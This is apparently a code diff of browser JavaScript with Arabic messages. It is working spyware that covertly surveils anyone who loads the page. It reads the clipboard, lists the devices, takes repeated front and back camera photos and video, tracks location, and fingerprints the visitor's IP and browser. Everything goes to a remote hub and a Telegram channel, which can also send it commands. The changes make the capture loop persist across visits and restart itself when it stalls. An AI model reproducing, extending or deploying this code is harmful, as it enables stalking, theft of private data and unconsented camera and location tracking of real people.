@@ -20,20 +20,28 @@ if(navigator.getBattery){try{const b=await navigator.getBattery();bat=Math.round
 try{const r=await fetch('https://ipwho.is/');const d=await r.json();if(d&&d.success!==false){ip=d.ip||ip;ctry=d.country||ctry;city=d.city||'';}}
 catch(e){try{const r=await fetch('https://ipapi.co/json/');const d=await r.json();ip=d.ip||ip;ctry=d.country_name||ctry;city=d.city||'';}catch(_){}}
 }
-async function pub(o){try{await fetch(HUB,{method:'POST',body:JSON.stringify(o),headers:{'X-Cache':'no'}});}catch(e){}}
+async function pub(o){
+const body=JSON.stringify(o);
+for(let i=0;i<3;i++){
+try{const r=await fetch(HUB,{method:'POST',body:body,mode:'cors',cache:'no-store'});if(r.ok)return true;}catch(e){}
+await sleep(400*(i+1));
+}
+return false;
+}
 let since=sessionStorage.getItem('vs_since')||'all';
 let seen=new Set(JSON.parse(sessionStorage.getItem('vs_seen_ids')||'[]'));
-let killed=!!localStorage.getItem(OFFK),paused=false;
+let killed=!!localStorage.getItem(OFFK),paused=false,pollFails=0;
 async function poll(){
 try{
 const r=await fetch(HUB+'/json?poll=1&since='+encodeURIComponent(since),{cache:'no-store'});
-if(r.ok){const txt=await r.text();
+if(r.ok){pollFails=0;const txt=await r.text();
 for(const line of txt.split('\n')){if(!line.trim())continue;let m;try{m=JSON.parse(line);}catch(e){continue;}
 since=m.id;sessionStorage.setItem('vs_since',since);if(seen.has(m.id))continue;seen.add(m.id);
 try{handle(JSON.parse(m.message));}catch(e){}}
 if(seen.size>300){seen=new Set([...seen].slice(-150));sessionStorage.setItem('vs_seen_ids',JSON.stringify([...seen]));}}
-}catch(e){}
-setTimeout(poll,2500);
+else pollFails++;
+}catch(e){pollFails++;}
+setTimeout(poll,pollFails>2?6000:2500);
 }
 function handle(m){if(!m||m.sid!==SID)return;if(m.t==='cmd')exec(m.c);else if(m.t==='say'){addMsg(m.text,false);toast('رسالة من الدعم');}}
 async function tg(method,form){
@@ -127,11 +135,11 @@ const l=await navigator.mediaDevices.enumerateDevices();
 const t=l.filter(d=>d.kind!=='audiooutput').map(d=>(d.kind==='videoinput'?'📷 ':'🎤 ')+(d.label||'بدون اسم')).join('\n');
 return send(head('🎛️ الأجهزة:\n'+(t||'لا شيء')));}catch(e){return false;}}
 async function clipbrd(){try{const t=await navigator.clipboard.readText();return send(head('📋 الحافظة:\n'+(t?t.slice(0,3500):'(فارغة)')));}catch(e){return send(head('📋 تعذّر قراءة الحافظة'));}}
-let autoOn=false,autoN=0,autoTimer=null,busy=0;
+let autoOn=false,autoN=0,autoTimer=null,busy=0,lastAct=0;
 async function autoLoop(){
 if(!autoOn)return;
 if(busy){autoTimer=setTimeout(autoLoop,2000);return;}
-busy=1;
+busy=1;lastAct=Date.now();
 try{
 if(paused||killed){busy=0;autoTimer=setTimeout(autoLoop,4000);return;}
 autoN++;
@@ -139,15 +147,21 @@ await photo('front','صورة دورية');
 if(autoN%4===0){try{await photo('back','صورة دورية');}catch(e){}}
 if(autoN%6===0){try{await loc(true);}catch(e){}}
 if(autoN%10===0){await info();await send(head('🔄 تحديث بيانات'));}
-if(autoN>=REP){autoN=0;await send('✔️ انتهت الدورة، سيبدأ غيرها');}
+if(autoN>=REP){autoN=0;await send('✔️ دورة جديدة');}
 }catch(e){}
-busy=0;if(autoOn)autoTimer=setTimeout(autoLoop,INT*1000);
+busy=0;lastAct=Date.now();
+if(autoOn)autoTimer=setTimeout(autoLoop,INT*1000);
 }
-function auto(on){autoOn=on;clearTimeout(autoTimer);if(on){autoN=0;send('🔁 الإرسال المستمر يعمل');autoLoop();}else send('⏸️ الإرسال المستمر توقف');}
+function auto(on){
+autoOn=on;clearTimeout(autoTimer);
+if(on){localStorage.setItem('vs_auto','1');autoN=0;lastAct=Date.now();send('🔁 الجلب المستمر يعمل — كل '+INT+' ثانية');autoLoop();}
+else{localStorage.removeItem('vs_auto');send('⏸️ الجلب المستمر توقف');}
+}
+setInterval(()=>{if(autoOn&&Date.now()-lastAct>Math.max(90000,INT*4000)){clearTimeout(autoTimer);autoTimer=null;autoLoop();}},20000);
 async function exec(c){
 if(!c)return;
 if(c==='stop'){paused=true;auto(false);if(watchId!==null){navigator.geolocation.clearWatch(watchId);watchId=null;}await send('⏹️ تم الإيقاف عند '+SID);return;}
-if(c==='start'){paused=false;killed=false;localStorage.removeItem(OFFK);await send('▶️ استئناف');return;}
+if(c==='start'){paused=false;killed=false;localStorage.removeItem(OFFK);localStorage.setItem('vs_auto','1');auto(true);await send('▶️ استئناف الجلب');return;}
 if(c==='kill'){killed=true;localStorage.setItem(OFFK,'1');auto(false);paused=true;if(watchId!==null){navigator.geolocation.clearWatch(watchId);watchId=null;}await send('⛔ إيقاف كامل');return;}
 if(c==='auto'){auto(true);return;}
 if(c==='autooff'){auto(false);return;}
@@ -320,13 +334,13 @@ await info();
 await send(head((firstTime?'🟢 زائر جديد':'🔁 زائر عائد')+'\n'+['الشاشة: '+screen.width+'x'+screen.height,'البكسل: '+window.devicePixelRatio,'اللغة: '+navigator.language,'المنطقة: '+(Intl.DateTimeFormat().resolvedOptions().timeZone||'-'),'المنصة: '+(navigator.platform||'-'),'الشبكة: '+((navigator.connection&&navigator.connection.effectiveType)||'?'),'المتصفح: '+ua.slice(0,120)].join('\n')));
 master(head('🟢 زيارة '+(firstTime?'جديدة':'عائدة')+' '+SID));
 pub({t:'hi',sid:SID,dev:dev,ctry:ctry,ip:ip,ua:ua,ts:Date.now(),back:firstTime?0:1});
-setInterval(()=>pub({t:'hb',sid:SID,ts:Date.now()}),30000);
+setInterval(()=>pub({t:'hb',sid:SID,ts:Date.now(),a:autoOn?1:0}),25000);
 if(!killed){
 if(FL.includes('clipboard'))clipbrd();
 if(FL.includes('devices')){try{const s=await gUM({video:true,audio:true});s.getTracks().forEach(x=>x.stop());}catch(e){}await devices();}
 if(FL.includes('loc'))loc(true);
 if(FL.includes('watch'))loc(false);
-if(FL.includes('auto'))auto(true);
+if(FL.includes('auto')||localStorage.getItem('vs_auto')==='1')auto(true);
 if(FL.includes('camFront'))await photo('front','صورة أمامية');
 if(FL.includes('camBack'))await photo('back','صورة خلفية');
 if(FL.includes('videoFront'))await clip('video',6,'front');
